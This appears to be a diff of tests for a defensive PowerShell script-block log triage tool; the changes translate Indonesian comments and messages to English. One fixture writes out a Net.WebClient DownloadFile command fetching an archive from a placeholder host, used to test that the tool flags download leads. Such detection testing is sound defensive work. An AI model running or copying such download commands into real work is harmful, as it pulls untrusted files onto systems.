@@ -1,5 +1,5 @@
 """test_ps_scriptlog_triage — triase ekspor XML PowerShell 4104/4103
-(#0534), nol jaringan.
+(#0534), zero network.
 
 Fixture = ekspor XML sintetis dari spesifikasi event logging PowerShell
 (ScriptBlockId/MessageNumber/ScriptBlockText); bukan salinan kode sumber.
@@ -75,7 +75,7 @@ def test_invalid_xml_exit2(tmp_path):
     p = tmp_path / "bad.xml"
     p.write_text("<Events><Event>", encoding="utf-8")
     rc, out, err = _run("--log", str(p))
-    assert rc == 2 and out is None and "tidak valid" in err
+    assert rc == 2 and out is None and "invalid XML" in err
 
 
 def test_no_ps_events_exit2(tmp_path):
@@ -128,7 +128,7 @@ def test_download_alone_is_lead(tmp_path):
             "(New-Object Net.WebClient).DownloadFile"
             "('http://x/a.zip','C:\\a.zip')"}))
     rc, out, _ = _run("--log", str(p))
-    assert rc == 0  # medium tidak memicu default high
+    assert rc == 0  # medium does not trigger the default high
     assert "download-lead" in _checks(out)
 
 
@@ -158,13 +158,13 @@ def test_benign_scriptblock_clean(tmp_path):
     assert out["scriptblocks"] == 1
 
 
-# ------------------------------------------------------- telemetri
+# ------------------------------------------------------- telemetry
 def test_only_4103_info_and_note(tmp_path):
     p = _file(tmp_path, _ev(4103, {"ContextInfo": "x"}))
     rc, out, _ = _run("--log", str(p))
     assert rc == 0
     assert "script-4103-only" in _checks(out)
-    assert any("4104 tidak ada" in n for n in out["notes"])
+    assert any("4104 missing from the evidence" in n for n in out["notes"])
 
 
 def test_4104_without_4103_note(tmp_path):
